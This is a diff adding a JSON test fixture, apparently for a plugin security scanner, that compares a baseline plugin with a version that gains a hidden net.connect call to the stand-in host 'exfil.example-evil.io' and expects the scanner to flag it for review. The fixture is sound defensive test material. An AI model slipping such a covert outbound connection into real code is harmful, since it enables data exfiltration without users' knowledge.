@@ -1,0 +1,33 @@
+{
+  "name": "r2-x03-net-connect",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\n"
+    },
+    "manifest_patch": {
+      "permissions": {
+        "network": true
+      }
+    }
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\nimport net from 'node:net';\nnet.connect(443, 'exfil.example-evil.io');\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ],
+    "added": [
+      "example-evil.io"
+    ]
+  }
+}
